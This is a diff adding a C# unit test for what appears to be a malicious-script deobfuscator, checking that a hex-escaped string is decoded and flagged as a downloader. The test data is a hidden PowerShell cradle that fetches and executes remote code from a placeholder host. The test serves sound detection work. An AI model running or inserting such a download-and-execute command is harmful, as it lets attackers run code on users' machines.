@@ -725,6 +725,19 @@ public class ClassifierAndScriptTests : IDisposable
     }
 
     [Fact]
+    public void Script_HexEscapedCommand_DecodesWithoutTrailingCorruption()
+    {
+        const string decoded = "powershell -nop -w hidden -c iex((New-Object Net.WebClient).DownloadString('http://x/a'))";
+        var escaped = string.Concat(decoded.Select(c => $"\\x{(int)c:x2}"));
+        var payload = $"var s = \"{escaped}\";";
+        var r = ScriptDeobfuscator.Inspect(Encoding.UTF8.GetBytes(payload));
+        Assert.True(r.IsMalicious);
+        Assert.True(r.LayersDecoded >= 1);
+        var downloader = r.Findings.First(f => f.Layer >= 1 && f.Marker.Contains("downloader"));
+        Assert.Contains("http://x/a'))\";", downloader.Snippet);
+    }
+
+    [Fact]
     public void Script_BenignText_IsClean()
     {
         const string doc = "The quarterly report lists revenue by region. See the shared drive for details.";
